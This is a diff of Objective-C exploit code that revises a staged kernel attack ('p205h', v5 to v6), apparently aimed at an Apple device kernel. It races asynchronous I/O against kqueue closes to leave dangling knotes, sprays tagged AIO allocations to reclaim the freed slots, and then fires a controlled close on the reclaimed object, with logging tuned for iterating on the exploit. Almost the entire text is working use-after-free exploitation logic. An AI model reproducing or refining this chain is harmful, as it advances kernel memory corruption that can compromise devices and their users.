@@ -497,6 +497,7 @@ static void p205h_start_hold(void) {
 /* p205h v3 — reverse-order chain derived from 23F77 disassembly + 18:10:31 panic .ips:
  * kevent(kqT) first on X's own knote K_new (normal lifecycle, keeps keep+K_old untouched);
  * in-type reclaim of slot X without touching K_old; single close(keep) f_detach-only put on reclaimed X. */
+static int g_p205h_extra_holds[64] = { -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1, -1 };
 + (NSString *)tapStage2 {
     static BOOL s_p205h_ranOnce = NO;
     NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"/tmp";
@@ -510,8 +511,8 @@ static void p205h_start_hold(void) {
     g_p205_lfd = lfd;
     int dirfd = open(docs.fileSystemRepresentation, O_RDONLY);
     if (dirfd >= 0) { fsync(dirfd); close(dirfd); }
-    p205_log([NSString stringWithFormat:@"=== p205h session %@ BUILD p205h-stage2-v5-recyclewaves-reclaimW-closekeep ===", LabLocalMilitaryNow() ?: @"?"]);
-    p205_log([NSString stringWithFormat:@"machine %@ os %@  hasKread=NO  v5: stop at 1st EAGAIN+keepKnote W (dangling knote K_old already live); recycle non-target fresh awe waves (kevent+close only on rkq kqueues, NEVER on keep) to walk zone magazine past 8-budget limit until W reclaimed; single close(keep) f_detach put.", [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @""]);
+    p205_log([NSString stringWithFormat:@"=== p205h session %@ BUILD p205h-stage2-v6-pool16W-reclaimany-closematched ===", LabLocalMilitaryNow() ?: @"?"]);
+    p205_log([NSString stringWithFormat:@"machine %@ os %@  hasKread=NO  v6: collect up to 16 freed W slots (keep_i NEVER closed on miss; non-target totKev==0 keep closed safe). Waves of 8 fresh awe check overlap with ANY pool W_i. On overlap X, fire single close(keep_i) on that specific keep_i (live X, f_detach only), keep reclaim kqueue untouched.", [LabDeviceProfile machine] ?: @"?", [LabDeviceProfile osversion] ?: @""]);
 
     NSFileManager *fm = [NSFileManager defaultManager];
     NSString *armPath = [docs stringByAppendingPathComponent:@"p205h_arm.txt"];
@@ -529,10 +530,10 @@ static void p205h_start_hold(void) {
     void *rbuf = calloc(1, 4096);
 
     if (!arm || killSw) {
-        p205_log(@"[gate] unarmed — create p205h_arm.txt and force-quit once to run v5 armed chain.");
+        p205_log(@"[gate] unarmed — create p205h_arm.txt and force-quit once to run v6 armed chain.");
         close(file); free(rbuf);
         if (lfd >= 0) { close(lfd); g_p205_lfd = -1; }
-        return @"p205h v5 unarmed stop";
+        return @"p205h v6 unarmed stop";
     }
 
     s_p205h_ranOnce = YES;
@@ -546,19 +547,21 @@ static void p205h_start_hold(void) {
         return @"p205h: closer create failed";
     }
 
+    /* Collect pool of distinct W slots with live knotes on their own keep_i fds. */
+    enum { MAXPOOL = 16 };
+    int poolKeep[MAXPOOL]; for (int i = 0; i < MAXPOOL; i++) poolKeep[i] = -1;
+    uint64_t poolW[MAXPOOL]; for (int i = 0; i < MAXPOOL; i++) poolW[i] = 0;
+    int nPool = 0, eagainHits = 0, nonEagainKept = 0;
     struct aiocb *occ = calloc(1, sizeof(struct aiocb));
-    int rounds = 120, eagainHits = 0, hitRound = -1;
-    int keep = -1;
-    uint64_t W = 0;
 
-    for (int r = 0; r < rounds; r++) {
-        if ([fm fileExistsAtPath:killPath]) { p205_log([NSString stringWithFormat:@"[hunt] kill switch at r%d — clean stop", r]); break; }
+    for (int r = 0; r < 160 && nPool < MAXPOOL; r++) {
+        if ([fm fileExistsAtPath:killPath]) { p205_log([NSString stringWithFormat:@"[hunt] kill switch at r%d", r]); break; }
         p205_fill_file_cb(occ, file, rbuf, 1, SIGEV_NONE, 0, 0);
         if (p205_do_aio_read(occ) != 0) { p205_reap_safe(occ, file); usleep(2000); continue; }
 
         int kq = kqueue();
         if (kq < 0) { p205_reap_safe(occ, file); continue; }
-        keep = dup(kq);
+        int keep = dup(kq);
         if (keep < 0) { close(kq); p205_reap_safe(occ, file); continue; }
 
         g_p205_closer_go = 0; g_p205_closer_done = 0;
@@ -575,162 +578,143 @@ static void p205h_start_hold(void) {
 
         p205_reap_safe(occ, file);
         int totKevPre = 0;
-        uint64_t preSd[32], preUd[32];
-        int nPre = p205_harvest_sdata(keep, preSd, preUd, 32, &totKevPre);
+        uint64_t preSd[32];
+        p205_harvest_sdata(keep, preSd, NULL, 32, &totKevPre);
         if (rc != 0 && saved == EAGAIN) eagainHits++;
 
-        if (totKevPre > 0) {
-            /* Stop at first keep-with-knotes round; ONLY safe to close later AFTER reclaiming W (or hold if not). */
-            W = preSd[0];
-            hitRound = r;
-            p205_log([NSString stringWithFormat:@"[r%d] keep totKev=%d sdataPtrs=%d (EAGAIN=%d) -> TARGET W=0x%llx udata0=0x%llx keep=%d left open (NO non-target kqueues leaked).", r, totKevPre, nPre, (int)(rc != 0 && saved == EAGAIN), (unsigned long long)W, (unsigned long long)preUd[0], keep]);
-            break;
+        if (totKevPre > 0 && preSd[0] != 0) {
+            if (rc == 0 || saved != EAGAIN) nonEagainKept++;
+            /* dedup W */
+            uint64_t wv = preSd[0];
+            int dupW = 0;
+            for (int i = 0; i < nPool; i++) if (poolW[i] == wv) dupW = 1;
+            if (!dupW && nPool < MAXPOOL) {
+                poolKeep[nPool] = keep;
+                poolW[nPool] = wv;
+                p205_log([NSString stringWithFormat:@"[pool %d] r=%d W[%d]=0x%llx keep=%d (EAGAIN=%d) — held open", nPool, r, nPool, (unsigned long long)wv, keep, (int)(rc != 0 && saved == EAGAIN)]);
+                nPool++;
+            } else {
+                /* Duplicate W address — do NOT close; hold fd via extra pool leak (never close a knote pointing to pool W). */
+                int placed = 0;
+                for (int e = 0; e < 64; e++) if (g_p205h_extra_holds[e] == -1) { g_p205h_extra_holds[e] = keep; keep = -1; placed = 1; break; }
+                if (!placed) { /* extremely unlikely: leave fd number unclosed intentionally (do NOT close) */ }
+            }
+        } else {
+            close(keep); /* totKev == 0 -> zero knotes detached -> safe no-op */
         }
-        close(keep); keep = -1;  /* totKev==0: detaches zero knotes -> safe no-op */
-        if (r < 6 || r % 20 == 0) p205_log([NSString stringWithFormat:@"[r%d] totKev=0 close(keep) safe no-op (eagainHits=%d)", r, eagainHits]);
+        usleep(3000);
     }
 
     g_p205_closer_stop = 1;
     __sync_lock_test_and_set(&g_p205_closer_go, 0);
     pthread_join(closer, NULL);
 
-    if (hitRound < 0 || W == 0 || keep < 0) {
-        p205_log([NSString stringWithFormat:@"[S2] No keep-with-knotes target (eagainHits=%d) — all keep fds verified totKev=0 before close. Clean exit-safe stop.", eagainHits]);
+    p205_log([NSString stringWithFormat:@"[pool] collected %d distinct W targets in hunt (eagainHits=%d nonEagainKept=%d). Starting bounded reclaim waves...", nPool, eagainHits, nonEagainKept]);
+    if (nPool == 0) {
+        p205_log(@"[pool] Zero pool targets — clean exit (no knotes leaked).");
         close(file); free(rbuf); free(occ);
         if (lfd >= 0) { close(lfd); g_p205_lfd = -1; }
-        return [NSString stringWithFormat:@"p205h v5: clean hunt no target (eagain=%d) — zero knotes leaked.", eagainHits];
+        return @"p205h v6: clean hunt, no knotes leaked (safe to close app).";
     }
 
-    /* Recycling reclaim waves: WAVE=8 slots/wave, up to 60 waves (<=480 fresh awe allocations).
-     * Non-target wave kqueues are recycled ONLY via TestC-proven kevent-drain + close on rkq — never touch keep! */
-    enum { WAVE = 8, MAXWAVES = 60 };
-    struct aiocb *rcbs = calloc(WAVE * MAXWAVES, sizeof(struct aiocb));
-    uint64_t tags[WAVE * MAXWAVES];
-    int nSprayOkTotal = 0, reclaimedSlot = -1, reclaimWave = -1;
-    int reclaimFd = -1;
-    uint64_t reclaimTag = 0;
-    int extraFdHolds[128]; int nExtraHolds = 0;   /* rkq kqueues with totKev>0 non-W knotes or EAGAIN anomalies — leaked safely */
+    /* Reclaim waves: up to 40 waves of 8 fresh awe; check overlap of spray knote sdata with ANY unreclaimed pool W_i. */
+    enum { WAVE = 8, MAXW = 40 };
+    struct aiocb *rcbs = calloc(WAVE * MAXW, sizeof(struct aiocb));
+    uint64_t rtag[WAVE * MAXW];
+    int reclaimedSlotFd[8]; uint64_t reclaimedX[8]; int reclaimedKeepIdx[8]; int nReclaimed = 0;
+    for (int i = 0; i < 8; i++) reclaimedSlotFd[i] = -1;
+    BOOL claimedW[16]; for (int i = 0; i < 16; i++) claimedW[i] = NO;
 
-    for (int wave = 0; wave < MAXWAVES && reclaimedSlot < 0; wave++) {
-        /* Alternate CPU affinity halves to cover both local and remote zone magazines. */
-        p205_pin(wave < 40 ? 7 : 3);
+    int holdsOpen[256]; int nHolds = 0;
 
+    for (int wave = 0; wave < MAXW && nReclaimed < 8; wave++) {
+        p205_pin(wave < 25 ? 7 : 3);
         int wfd[WAVE]; for (int w = 0; w < WAVE; w++) wfd[w] = -1;
-        int okThisWave = 0;
+        int okWave = 0;
         for (int w = 0; w < WAVE; w++) {
             int idx = wave * WAVE + w;
             wfd[w] = kqueue();
             if (wfd[w] < 0) continue;
-            uint64_t tag = 0xD205F5000000ULL | ((uint64_t)wave << 8) | (uint64_t)w;
-            tags[idx] = tag;
+            uint64_t tag = 0xD205F6000000ULL | ((uint64_t)wave << 8) | (uint64_t)w;
+            rtag[idx] = tag;
             p205_fill_file_cb(&rcbs[idx], file, rbuf, 16, SIGEV_KEVENT, wfd[w], tag);
-            if (p205_do_aio_read(&rcbs[idx]) == 0) okThisWave++;
+            if (p205_do_aio_read(&rcbs[idx]) == 0) okWave++;
         }
-        nSprayOkTotal += okThisWave;
         usleep(15000);
 
-        /* First pass: check reclaim on W (by sdata==W AND our tag, and flag any other sdata==W too). */
-        int sdataWCountTotal = 0;
+        /* Match spray knotes against any unclaimed pool W_i. */
+        int matchedThisWave = 0;
+        BOOL wfdUsed[WAVE]; for (int w = 0; w < WAVE; w++) wfdUsed[w] = NO;
         for (int w = 0; w < WAVE; w++) {
             if (wfd[w] < 0) continue;
             uint64_t tS[16], tU[16];
             int nn = p205_harvest_sdata(wfd[w], tS, tU, 16, NULL);
             for (int j = 0; j < nn; j++) {
-                if (tS[j] == W) {
-                    sdataWCountTotal++;
-                    if (reclaimedSlot < 0) {
-                        reclaimedSlot = w;
-                        reclaimWave = wave;
-                        reclaimFd = wfd[w];
-                        reclaimTag = tU[j];
+                for (int pi = 0; pi < nPool; pi++) {
+                    if (!claimedW[pi] && tS[j] == poolW[pi] && tU[j] == rtag[wave * WAVE + w] && nReclaimed < 8) {
+                        claimedW[pi] = YES;
+                        reclaimedSlotFd[nReclaimed] = wfd[w];
+                        reclaimedX[nReclaimed] = poolW[pi];
+                        reclaimedKeepIdx[nReclaimed] = pi;
+                        nReclaimed++;
+                        matchedThisWave++;
+                        wfdUsed[w] = YES;
+                        p205_log([NSString stringWithFormat:@"[MATCH] wave=%d slot w=%d rkqFd=%d reclaimed W[%d]=0x%llx (udata tag matched 0x%llx)! Counterpart keep=%d", wave, w, wfd[w], pi, (unsigned long long)poolW[pi], (unsigned long long)tU[j], poolKeep[pi]]);
+                        break;
                     }
                 }
             }
         }
 
-        if (wave == 0 || wave % 10 == 9 || reclaimedSlot >= 0) {
-            uint64_t firstSd[3] = {0,0,0}; int gotSd = 0;
-            for (int w = 0; w < WAVE && gotSd < 3; w++) {
-                if (wfd[w] < 0) continue;
-                uint64_t tS[8];
-                int nn = p205_harvest_sdata(wfd[w], tS, NULL, 8, NULL);
-                for (int j = 0; j < nn && gotSd < 3; j++) firstSd[gotSd++] = tS[j];
-            }
-            p205_log([NSString stringWithFormat:@"[R-wave %d] sprayOk=%d totalSprayOk=%d sdata==W hits=%d reclaimed=%d sampleSdata=[0x%llx,0x%llx,0x%llx] (target W=0x%llx)", wave, okThisWave, nSprayOkTotal, sdataWCountTotal, reclaimedSlot, (unsigned long long)firstSd[0], (unsigned long long)firstSd[1], (unsigned long long)firstSd[2], (unsigned long long)W]);
+        if (wave % 5 == 0 || matchedThisWave > 0) {
+            p205_log([NSString stringWithFormat:@"[R-wave %d] sprayOk=%d matched=%d cumulativeReclaimed=%d/%d pool", wave, okWave, matchedThisWave, nReclaimed, nPool]);
         }
 
-        if (reclaimedSlot >= 0) {
-            /* Close/leak remaining wave fds without touching reclaimFd (keep it untouched). */
-            for (int w = 0; w < WAVE; w++) {
-                if (wfd[w] < 0 || wfd[w] == reclaimFd) continue;
-                if (wfd[w] != -1) {
-                    int totK = 0; p205_harvest_sdata(wfd[w], NULL, NULL, 0, &totK);
-                    if (totK == 0) { close(wfd[w]); }
-                    else { struct kevent tk[16]; struct timespec t0 = {0,0}; (void)kevent(wfd[w], NULL, 0, tk, 16, &t0); close(wfd[w]); }
-                }
-            }
-            break;
-        }
-
-        /* Missed W this wave: recycle ALL wave kqueues cleanly to free per-proc AIO budget.
-         * TestC proved non-blocking kevent + close on normal live SIGEV_KEVENT awe survives.
-         * Double-check no knote on this rkq has sdata==W before touching it (extra paranoia). */
-        int recycledCount = 0;
+        /* Recycle only UNMATCHED wave kqueues cleanly (kevent+close on rkq only — never on pool keep_i). */
         for (int w = 0; w < WAVE; w++) {
-            if (wfd[w] < 0) continue;
-            int totK = 0;
+            if (wfd[w] < 0 || wfdUsed[w]) continue;
+            /* Skip any rkq that has sdata in poolW (paranoia) */
             uint64_t tS[16];
-            int nn = p205_harvest_sdata(wfd[w], tS, NULL, 16, &totK);
-            int hasW = 0;
-            for (int j = 0; j < nn; j++) if (tS[j] == W) hasW = 1;
-            if (hasW) continue;   /* never touch a kqueue whose knote points at W (should have been caught above) */
-            if (totK == 0) {
-                close(wfd[w]);
-                recycledCount++;
-            } else {
+            int nn = p205_harvest_sdata(wfd[w], tS, NULL, 16, NULL);
+            int inPool = 0;
+            for (int j = 0; j < nn; j++) for (int pi = 0; pi < nPool; pi++) if (tS[j] == poolW[pi]) inPool = 1;
+            if (inPool) { if (nHolds < 256) holdsOpen[nHolds++] = wfd[w]; continue; }
+            int totK = 0; p205_harvest_sdata(wfd[w], NULL, NULL, 0, &totK);
+            if (totK == 0) close(wfd[w]);
+            else {
                 struct kevent tk[16]; struct timespec t0 = {0,0};
-                int krK = kevent(wfd[w], NULL, 0, tk, 16, &t0);
-                (void)krK;
+                (void)kevent(wfd[w], NULL, 0, tk, 16, &t0);
                 usleep(1000);
                 int totAfter = 0; p205_harvest_sdata(wfd[w], NULL, NULL, 0, &totAfter);
-                if (totAfter == 0) {
-                    close(wfd[w]); recycledCount++;
-                } else {
-                    /* knote still attached after kevent — DO NOT close blindly; hold open in extra list */
-                    if (nExtraHolds < 128) extraFdHolds[nExtraHolds++] = wfd[w];
-                    (void)extraFdHolds;
-                }
+                if (totAfter == 0) close(wfd[w]);
+                else if (nHolds < 256) holdsOpen[nHolds++] = wfd[w];
             }
         }
-        (void)nExtraHolds;
-        if (recycledCount < WAVE / 2 && wave < 5) {
-            p205_log([NSString stringWithFormat:@"[R-wave %d] low recycle rate (%d/%d) — continuing bounded waves.", wave, recycledCount, WAVE]);
-        }
+    }
+    (void)holdsOpen;
+
+    /* Now fire ONE single close(keep_i) per reclaimed counterpart — each points to a live reclaimed awe X. */
+    int survivedPuts = 0;
+    for (int i = 0; i < nReclaimed; i++) {
+        int pi = reclaimedKeepIdx[i];
+        int kfd = poolKeep[pi];
+        if (kfd < 0) continue;
+        int cntW = p205h_count_sdata(kfd, reclaimedX[i]);
+        p205_log([NSString stringWithFormat:@"[PUT %d] close(keep=%d) for reclaimed X=0x%llx (keepHasX knotes=%d, reclaimFd=%d left open) — f_detach only...", i, kfd, (unsigned long long)reclaimedX[i], cntW, reclaimedSlotFd[i]]);
+        close(kfd);
+        poolKeep[pi] = -1;
+        survivedPuts++;
+        p205_log([NSString stringWithFormat:@"[PUT %d] SURVIVED close(keep) on reclaimed X=0x%llx.", i, (unsigned long long)reclaimedX[i]]);
     }
 
-    p205_pin(7);
-    if (reclaimedSlot < 0) {
-        int keepHasWStill = p205h_count_sdata(keep, W);
-        p205_log([NSString stringWithFormat:@"[R] Slot W=0x%llx NOT reclaimed after bounded waves (totalSprayOk=%d). keepHasW=%d keep=%d STILL open & untouched. Holding process (no blind exit put). Pull log before force-quit.", (unsigned long long)W, nSprayOkTotal, keepHasWStill, keep]);
-        p205h_start_hold();
-        if (lfd >= 0) { close(lfd); g_p205_lfd = -1; }
-        return [NSString stringWithFormat:@"p205h v5: K_old live on keep but W un-reclaimed after waves (sprayOk=%d). Pull log before force-quit.", nSprayOkTotal];
-    }
-
-    /* Reclaimed: fire SINGLE f_detach-only close(keep) on live reclaimed awe W. */
-    int keepHasW = p205h_count_sdata(keep, W);
-    p205_log([NSString stringWithFormat:@"[PUT] W=0x%llx RECLAIMED on wave=%d slot=%d fd=%d tag=0x%llx; keepHasW=%d. Firing SINGLE close(keep)...", (unsigned long long)W, reclaimWave, reclaimedSlot, reclaimFd, (unsigned long long)reclaimTag, keepHasW]);
-    close(keep); keep = -1;
-    usleep(5000);
-    uint64_t tS[16], tU[16];
-    int nnAfter = p205_harvest_sdata(reclaimFd, tS, tU, 16, NULL);
-    int ownStill = 0;
-    for (int j = 0; j < nnAfter; j++) if (tS[j] == W && tU[j] == reclaimTag) ownStill++;
-    p205_log([NSString stringWithFormat:@"[PUT] SURVIVED close(keep) single f_detach put on reclaimed awe W=0x%llx! Owner knote on reclaimFd=%d still attached matching tag: %d (sdata knotes on reclaimFd=%d). keep closed cleanly.", (unsigned long long)W, reclaimFd, ownStill, nnAfter]);
-    p205_log(@"[DONE] Process HELD OPEN with reclaimFd + any held kqueues open — pull p205h_log.txt via USB BEFORE force-quit. hasKread=NO.");
+    /* Unmatched pool keeps still hold dangling knotes to un-reclaimed W — keep them open and hold process so exit never detaches them blindly. */
+    int remUnmatched = 0;
+    for (int i = 0; i < nPool; i++) if (poolKeep[i] >= 0) remUnmatched++;
+    for (int e = 0; e < 64; e++) if (g_p205h_extra_holds[e] >= 0) remUnmatched++;
+    p205_log([NSString stringWithFormat:@"[SUMMARY] SURVIVED single-put close on %d reclaimed targets (reclaim kqueues held open). Remaining unreclaimed dangling keep fds still held open: %d. Process HELD OPEN — pull p205h_log.txt via USB BEFORE force-quit. hasKread=NO.", survivedPuts, remUnmatched]);
     p205h_start_hold();
     if (lfd >= 0) { close(lfd); g_p205_lfd = -1; }
-    return [NSString stringWithFormat:@"p205h v5: RECLAIMED W=0x%llx (wave %d) + SURVIVED close(keep) single put! Pull log before force-quit.", (unsigned long long)W, reclaimWave];
+    return [NSString stringWithFormat:@"p205h v6: reclaimed=%d survivedPuts=%d remUnreclaimedHeld=%d — pull log before force-quit.", nReclaimed, survivedPuts, remUnmatched];
 }
 
 @end
